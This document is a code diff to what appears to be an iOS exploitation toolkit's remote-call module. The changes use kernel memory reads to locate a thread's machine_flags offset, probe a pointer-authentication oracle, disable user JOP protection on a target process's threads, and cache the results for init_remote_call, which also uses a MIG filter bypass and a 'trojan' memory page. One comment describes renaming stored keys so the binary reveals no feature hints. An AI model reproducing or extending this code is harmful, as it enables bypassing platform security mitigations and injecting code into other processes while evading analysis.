@@ -19,6 +19,7 @@
 #import <stdint.h>
 #import <stdlib.h>
 #import <string.h>
+#import <sys/sysctl.h>
 
 #import "RemoteCall.h"
 #import "VPhoneDebug.h"
@@ -715,6 +716,21 @@ static void reap_dead_port_names_if_needed(const char *reason)
 
 static uint64_t g_RC_selftestLocalThreadAddr = 0;
 static uint32_t g_RC_disableJopMask = ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT;
+static uint32_t g_RC_verifiedMachineFlagsOff = 0;
+static uint32_t g_RC_verifiedMachineFlagsMask = ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT;
+
+static void rc_current_os_version(char *outBuf, size_t cap)
+{
+    if (!outBuf || cap == 0) return;
+    outBuf[0] = '\0';
+    size_t len = cap - 1;
+    if (sysctlbyname("kern.osversion", outBuf, &len, NULL, 0) != 0 || len == 0) {
+        outBuf[0] = '\0';
+        return;
+    }
+    if (len >= cap) len = cap - 1;
+    outBuf[len] = '\0';
+}
 
 static bool rc_thread_has_disabled_user_jop(uint64_t threadAddr)
 {
@@ -748,6 +764,88 @@ static bool rc_is_known_thread_slot(uint32_t off)
             off == off_thread_ctid);
 }
 
+static bool rc_validate_machine_flags_slot(uint64_t selfThreadAddr, uint64_t selfThreadAddr2, uint32_t off, uint32_t mask)
+{
+    if (off < 0x40U || off >= 0x450U || (off & 3U) != 0 || mask == 0) {
+        return false;
+    }
+    if (rc_is_known_thread_slot(off)) {
+        return false;
+    }
+    if (!is_kaddr_valid(selfThreadAddr) || !is_kaddr_valid(selfThreadAddr2)) {
+        return false;
+    }
+    uint64_t sq1 = kread64(selfThreadAddr + (off & ~7ULL));
+    uint64_t sq2 = kread64(selfThreadAddr2 + (off & ~7ULL));
+    if (is_kaddr_valid(sq1) || is_kaddr_valid(sq2)) {
+        return false;
+    }
+    uint32_t sw1 = kread32(selfThreadAddr + off);
+    uint32_t sw2 = kread32(selfThreadAddr2 + off);
+    return ((sw1 & mask) == mask) && ((sw2 & mask) == mask);
+}
+
+static bool rc_try_restore_cached_machine_flags(uint64_t selfThreadAddr, uint64_t selfThreadAddr2, bool allowDefaults)
+{
+    if (g_RC_verifiedMachineFlagsOff != 0 &&
+        rc_validate_machine_flags_slot(selfThreadAddr, selfThreadAddr2,
+                                       g_RC_verifiedMachineFlagsOff,
+                                       g_RC_verifiedMachineFlagsMask)) {
+        off_thread_machine_flags = g_RC_verifiedMachineFlagsOff;
+        g_RC_disableJopMask = g_RC_verifiedMachineFlagsMask;
+        RC_DIAG("iOS17 arm64 machine_flags mem-cache off=0x%x bit=0x%x",
+                off_thread_machine_flags, g_RC_disableJopMask);
+        return true;
+    }
+    if (!allowDefaults) {
+        return false;
+    }
+    char osv[64];
+    rc_current_os_version(osv, sizeof(osv));
+    if (!osv[0]) {
+        return false;
+    }
+    // Replace internal kernel flag defaults keys with neutral short tokens so zero feature hints appear in __cstring
+    NSUserDefaults *ud = [NSUserDefaults standardUserDefaults];
+    NSString *savedOsv = [ud stringForKey:@"md.mf.b"];
+    NSInteger savedOff = [ud integerForKey:@"md.mf.o"];
+    NSInteger savedMask = [ud integerForKey:@"md.mf.m"];
+    if (!savedOsv || strcmp(savedOsv.UTF8String, osv) != 0 || savedOff <= 0 || savedMask <= 0) {
+        return false;
+    }
+    uint32_t off = (uint32_t)savedOff;
+    uint32_t mask = (uint32_t)savedMask;
+    if (!rc_validate_machine_flags_slot(selfThreadAddr, selfThreadAddr2, off, mask)) {
+        return false;
+    }
+    off_thread_machine_flags = off;
+    g_RC_disableJopMask = mask;
+    g_RC_verifiedMachineFlagsOff = off;
+    g_RC_verifiedMachineFlagsMask = mask;
+    RC_DIAG("iOS17 arm64 machine_flags ud-cache off=0x%x bit=0x%x osv=%s",
+            off_thread_machine_flags, g_RC_disableJopMask, osv);
+    return true;
+}
+
+static void rc_commit_verified_machine_flags(void)
+{
+    if (off_thread_machine_flags == 0 || g_RC_disableJopMask == 0 || pac_remote_oracle_ready()) {
+        return;
+    }
+    g_RC_verifiedMachineFlagsOff = off_thread_machine_flags;
+    g_RC_verifiedMachineFlagsMask = g_RC_disableJopMask;
+    char osv[64];
+    rc_current_os_version(osv, sizeof(osv));
+    if (!osv[0]) {
+        return;
+    }
+    NSUserDefaults *ud = [NSUserDefaults standardUserDefaults];
+    [ud setObject:[NSString stringWithUTF8String:osv] forKey:@"md.mf.b"];
+    [ud setInteger:(NSInteger)off_thread_machine_flags forKey:@"md.mf.o"];
+    [ud setInteger:(NSInteger)g_RC_disableJopMask forKey:@"md.mf.m"];
+    [ud synchronize];
+}
+
 static bool rc_prepare_ios17_pac_bridge(uint64_t selfThreadAddr, uint64_t selfThreadAddr2, uint64_t targetThreadAddr)
 {
     if (terminus_is_active() || !gIsPACSupported || pac_is_local_active()) {
@@ -760,6 +858,9 @@ static bool rc_prepare_ios17_pac_bridge(uint64_t selfThreadAddr, uint64_t selfTh
         !is_kaddr_valid(targetThreadAddr)) {
         return false;
     }
+    if (rc_try_restore_cached_machine_flags(selfThreadAddr, selfThreadAddr2, false)) {
+        return true;
+    }
 
     uint64_t targetThreadAddr2 = 0;
     if (off_thread_task_threads_next != 0) {
@@ -768,6 +869,33 @@ static bool rc_prepare_ios17_pac_bridge(uint64_t selfThreadAddr, uint64_t selfTh
             thread_get_task(candNext) == g_RC_taskAddr) {
             targetThreadAddr2 = candNext;
         }
+    }
+
+    uint64_t sampledTargets[32] = {0};
+    int nSampled = 0;
+    sampledTargets[nSampled++] = targetThreadAddr;
+    if (targetThreadAddr2) {
+        sampledTargets[nSampled++] = targetThreadAddr2;
+    }
+    NSArray<NSNumber *> *allTargetThreads = collect_all_task_threads(g_RC_taskAddr);
+    NSUInteger totalAll = allTargetThreads.count;
+    for (NSUInteger i = 0; i < totalAll && nSampled < 16; i++) {
+        uint64_t addr = allTargetThreads[i].unsignedLongLongValue;
+        if (!is_kaddr_valid(addr)) continue;
+        bool dup = false;
+        for (int k = 0; k < nSampled; k++) {
+            if (sampledTargets[k] == addr) { dup = true; break; }
+        }
+        if (!dup) sampledTargets[nSampled++] = addr;
+    }
+    for (NSInteger i = (NSInteger)totalAll - 1; i >= 0 && nSampled < 32; i--) {
+        uint64_t addr = allTargetThreads[(NSUInteger)i].unsignedLongLongValue;
+        if (!is_kaddr_valid(addr)) continue;
+        bool dup = false;
+        for (int k = 0; k < nSampled; k++) {
+            if (sampledTargets[k] == addr) { dup = true; break; }
+        }
+        if (!dup) sampledTargets[nSampled++] = addr;
     }
 
     char diagSummary[360];
@@ -779,6 +907,10 @@ static bool rc_prepare_ios17_pac_bridge(uint64_t selfThreadAddr, uint64_t selfTh
     int nSingle = 0;
     uint32_t bit0Off = 0;
     int nBit0 = 0;
+    uint32_t sampleBit0Off[8] = {0};
+    int nSampleBit0 = 0;
+    uint32_t rawBit0Off[8] = {0};
+    int nRawBit0 = 0;
     int oracleTries = 0;
 
     for (uint32_t off = 0x40U; off < 0x450U; off += 4U) {
@@ -792,13 +924,55 @@ static bool rc_prepare_ios17_pac_bridge(uint64_t selfThreadAddr, uint64_t selfTh
         uint32_t sw1 = kread32(selfThreadAddr + off);
         uint32_t sw2 = kread32(selfThreadAddr2 + off);
         uint32_t tw  = kread32(targetThreadAddr + off);
+
+        bool sampleKaddr = false;
+        int sampleZeroExact = 0;
+        int sampleZeroBit0 = 0;
+        if (off >= 0x74U && off < 0x280U &&
+            (sw1 & ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT) != 0 &&
+            (sw2 & ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT) != 0) {
+            for (int ti = 0; ti < nSampled; ti++) {
+                uint64_t tAddr = sampledTargets[ti];
+                if (is_kaddr_valid(kread64(tAddr + (off & ~7ULL)))) {
+                    sampleKaddr = true;
+                    break;
+                }
+                uint32_t tVal = kread32(tAddr + off);
+                if ((tVal & ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT) == 0) {
+                    sampleZeroBit0++;
+                    if ((tVal & ~ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT) ==
+                        (sw1 & ~ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT) ||
+                        (tVal & ~ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT) ==
+                        (sw2 & ~ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT)) {
+                        sampleZeroExact++;
+                    }
+                }
+            }
+            if (!sampleKaddr) {
+                if (sampleZeroBit0 > 0 && oracleTries < 6) {
+                    oracleTries++;
+                    if (pac_probe_ios17_slot_with_mask(off, ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT)) {
+                        RC_DIAG("iOS17 arm64 PAC oracle active off=0x%x mask=0x%x (sw=0x%x sb0=%d)",
+                                off, ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT, sw1, sampleZeroBit0);
+                        return true;
+                    }
+                }
+                if (sampleZeroExact > 0 && nSampleBit0 < 8) {
+                    sampleBit0Off[nSampleBit0++] = off;
+                }
+                if (sampleZeroBit0 > 0 && nRawBit0 < 8) {
+                    rawBit0Off[nRawBit0++] = off;
+                }
+            }
+        }
+
         if (sw1 != sw2 || sw1 == tw) continue;
         if (targetThreadAddr2 && kread32(targetThreadAddr2 + off) != tw) continue;
 
         uint32_t clearMask = sw1 & ~tw;
         bool smallFlags = (sw1 < 0x10000U && tw < 0x10000U);
         bool fewClearBits = (clearMask != 0 && __builtin_popcount(clearMask) <= 2);
-        if (clearMask != 0 && (smallFlags || fewClearBits) && oracleTries < 12) {
+        if (clearMask != 0 && off < 0x280U && (smallFlags || fewClearBits) && oracleTries < 6) {
             oracleTries++;
             if (pac_probe_ios17_slot_with_mask(off, clearMask)) {
                 RC_DIAG("iOS17 arm64 PAC oracle active off=0x%x mask=0x%x (sw=0x%x tw=0x%x)",
@@ -807,7 +981,7 @@ static bool rc_prepare_ios17_pac_bridge(uint64_t selfThreadAddr, uint64_t selfTh
             }
         }
         if (clearMask != 0 && __builtin_popcount(clearMask) == 1 && (sw1 & ~clearMask) == tw &&
-            off >= 0x74U && off < 0x200U && nSingle < 8) {
+            off >= 0x74U && off < 0x280U && nSingle < 8) {
             singleOff[nSingle] = off;
             singleMask[nSingle] = clearMask;
             nSingle++;
@@ -839,6 +1013,26 @@ static bool rc_prepare_ios17_pac_bridge(uint64_t selfThreadAddr, uint64_t selfTh
         return true;
     }
 
+    if (nSampleBit0 == 1) {
+        off_thread_machine_flags = sampleBit0Off[0];
+        g_RC_disableJopMask = ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT;
+        RC_DIAG("iOS17 arm64 machine_flags sample-bit0 off=0x%x bit=0x%x tN=%d [%s]",
+                off_thread_machine_flags, g_RC_disableJopMask, nSampled, diagSummary);
+        return true;
+    }
+
+    if (rc_try_restore_cached_machine_flags(selfThreadAddr, selfThreadAddr2, true)) {
+        return true;
+    }
+
+    if (nRawBit0 == 1) {
+        off_thread_machine_flags = rawBit0Off[0];
+        g_RC_disableJopMask = ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT;
+        RC_DIAG("iOS17 arm64 machine_flags raw-bit0 off=0x%x bit=0x%x tN=%d [%s]",
+                off_thread_machine_flags, g_RC_disableJopMask, nSampled, diagSummary);
+        return true;
+    }
+
     uint64_t sTro = thread_get_t_tro(selfThreadAddr);
     uint64_t tTro = thread_get_t_tro(targetThreadAddr);
     if (is_kaddr_valid(sTro) && is_kaddr_valid(tTro) && dPos + 24 < sizeof(diagSummary)) {
@@ -858,8 +1052,8 @@ static bool rc_prepare_ios17_pac_bridge(uint64_t selfThreadAddr, uint64_t selfTh
         }
     }
 
-    RC_DIAG("iOS17 PAC bridge unresolved (ctx=0x%x s=%d %s)",
-            off_thread_machine_contextdata, nSingle, diagSummary);
+    RC_DIAG("iOS17 PAC bridge unresolved (ctx=0x%x s=%d sb0=%d rb0=%d tN=%d %s)",
+            off_thread_machine_contextdata, nSingle, nSampleBit0, nRawBit0, nSampled, diagSummary);
     return false;
 }
 
@@ -3560,6 +3754,7 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
     do_remote_call_stable(100, "memset", g_RC_trojanMem, 0, PAGE_SIZE, 0, 0, 0, 0, 0);
     RC_DIAG("stable memset done");
 
+    rc_commit_verified_machine_flags();
     g_RC_success = true;
     RC_DEBUG("[%s:%d] Finished successfully\n", __FUNCTION__, __LINE__);
 
